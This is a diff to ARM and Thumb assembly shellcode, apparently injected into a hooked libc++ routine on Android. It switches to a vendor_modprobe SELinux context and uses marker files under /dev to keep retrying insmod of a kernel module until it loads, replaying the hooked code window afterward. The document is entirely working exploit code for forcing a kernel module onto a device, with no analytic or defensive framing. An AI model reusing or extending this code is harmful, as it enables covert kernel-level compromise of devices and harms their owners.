@@ -43,6 +43,12 @@ libcxx_arm_data:
 arm_mutex_file:
     .asciz "/dev/df"
 .balign 4
+arm_dfm0_file:
+    .asciz "/dev/dfm0"
+.balign 4
+arm_gate_file:
+    .asciz "/dev/dfg0"
+.balign 4
 arm_selinux_ctx:
     .asciz "u:r:vendor_modprobe:s0"
 arm_selinux_ctx_end:
@@ -85,15 +91,56 @@ libcxx_arm_start:
     cmp     r0, #1
     bne     arm_return
 
-    // Mutex: openat(AT_FDCWD, "/dev/df", O_CREAT|O_EXCL|O_CLOEXEC, 0)
+    // Marker: touch /dev/df on every entry (the app's poll watches it).
+    // No O_EXCL: this file existing must NOT stop the insmod retry below -
+    // a decayed ko page means the first attempt failed and must be retried.
     movw32  r0, 0xFFFFFF9C              // AT_FDCWD
     adr     r1, arm_mutex_file
+    movw32  r2, (O_CREAT|O_CLOEXEC)
+    mov     r3, #0
+    movw32  r7, SYS_openat
+    svc     0
+    cmp     r0, #0
+    blt     arm_skipmark
+    mov     r7, #SYS_close
+    svc     0
+arm_skipmark:
+
+    // Module already loaded? (dfm0 created by the ko's bootstrap) - plain
+    // pass-through, stop retrying.
+    movw32  r0, 0xFFFFFF9C
+    adr     r1, arm_dfm0_file
+    movw32  r2, O_RDONLY
+    mov     r3, #0
+    movw32  r7, SYS_openat
+    svc     0
+    cmp     r0, #0
+    blt     arm_gate
+    mov     r7, #SYS_close
+    svc     0
+    b       arm_return
+
+    // Retry gate: create /dev/dfg0; if a previous attempt left it behind
+    // (its ko page decayed before insmod could read the file), unlink and
+    // retry - every hook call retries until the module actually loads.
+arm_gate:
+    movw32  r0, 0xFFFFFF9C
+    adr     r1, arm_gate_file
     movw32  r2, (O_CREAT|O_EXCL|O_CLOEXEC)
     mov     r3, #0
     movw32  r7, SYS_openat
     svc     0
-    cmp     r0, #0                      // fd >= 0 = we created the mutex;
-    blt     arm_return                  // any negative fd (EEXIST etc.) = return
+    cmp     r0, #0
+    blt     arm_retry
+    mov     r7, #SYS_close
+    svc     0
+    b       arm_go
+arm_retry:
+    movw32  r0, 0xFFFFFF9C
+    adr     r1, arm_gate_file
+    movw32  r7, SYS_unlink
+    svc     0
+arm_go:
 
     sub     sp, sp, #16
 
@@ -198,6 +245,12 @@ libcxx_thumb_data:
 thumb_mutex_file:
     .asciz "/dev/df"
 .balign 4
+thumb_dfm0_file:
+    .asciz "/dev/dfm0"
+.balign 4
+thumb_gate_file:
+    .asciz "/dev/dfg0"
+.balign 4
 thumb_selinux_ctx:
     .asciz "u:r:vendor_modprobe:s0"
 thumb_selinux_ctx_end:
@@ -264,17 +317,49 @@ libcxx_thumb_start:
     svc     0
     pop     {r0-r3, r7}
 
-    // Mutex: openat(AT_FDCWD, "/dev/df", O_CREAT|O_EXCL|O_CLOEXEC, 0)
+    // Marker: touch /dev/df on every entry (the app's poll watches it).
+    // No O_EXCL: this file existing must NOT stop the insmod retry below -
+    // a decayed ko page means the first attempt failed and must be retried.
     movw32  r0, 0xFFFFFF9C              // AT_FDCWD
     adr     r1, thumb_mutex_file
+    movw32  r2, (O_CREAT|O_CLOEXEC)
+    mov     r3, #0
+    movw32  r7, SYS_openat
+    svc     0
+    cmp     r0, #0
+    blt     thumb_skipmark
+    mov     r7, #SYS_close
+    svc     0
+thumb_skipmark:
+
+    // Module already loaded? (dfm0 created by the ko's bootstrap) - plain
+    // pass-through, stop retrying.
+    movw32  r0, 0xFFFFFF9C
+    adr     r1, thumb_dfm0_file
+    movw32  r2, O_RDONLY
+    mov     r3, #0
+    movw32  r7, SYS_openat
+    svc     0
+    cmp     r0, #0
+    blt     thumb_gate
+    mov     r7, #SYS_close
+    svc     0
+    b       thumb_return
+
+    // Retry gate: create /dev/dfg0; if a previous attempt left it behind
+    // (its ko page decayed before insmod could read the file), unlink and
+    // retry - every hook call retries until the module actually loads.
+thumb_gate:
+    movw32  r0, 0xFFFFFF9C
+    adr     r1, thumb_gate_file
     movw32  r2, (O_CREAT|O_EXCL|O_CLOEXEC)
     mov     r3, #0
     movw32  r7, SYS_openat
     svc     0
-    cmp     r0, #0                      // fd >= 0 = created; negative = exists
-    blt     thumb_eexist                // already present: replay-and-return
+    cmp     r0, #0
+    blt     thumb_retry
 
-    // dfp1: mutex created (first init entry)
+    // dfp1: gate created (first insmod attempt starting)
     push    {r0-r3, r7}
     movw32  r0, 0xFFFFFF9C
     adr     r1, thumb_dfp1
@@ -285,6 +370,14 @@ libcxx_thumb_start:
     mov     r7, #SYS_close
     svc     0
     pop     {r0-r3, r7}
+    b       thumb_go
+
+thumb_retry:
+    movw32  r0, 0xFFFFFF9C
+    adr     r1, thumb_gate_file
+    movw32  r7, SYS_unlink
+    svc     0
+thumb_go:
 
     sub     sp, sp, #16
 
@@ -325,7 +418,6 @@ libcxx_thumb_start:
     svc     0
     pop     {r0-r3, r7}
     b       thumb_eexist
-
 thumb_child:
     // ── worker child ──────────────────────────────────────────────────────
     sub     sp, sp, #32
@@ -383,8 +475,9 @@ thumb_myexit:
     svc     0
 
 thumb_eexist:
-    // dfp4: reaching here means the shellcode is running and is about to
-    // replay the hook window + jmpback (first init re-entry, or mutex seen)
+    // dfp4: about to replay the hook window + jmpback (clone parent, or a
+    // retry pass). Reached on every non-child entry now that the gate is
+    // retry-based instead of one-shot.
     push    {r0-r3, r7}
     movw32  r0, 0xFFFFFF9C
     adr     r1, thumb_dfp4
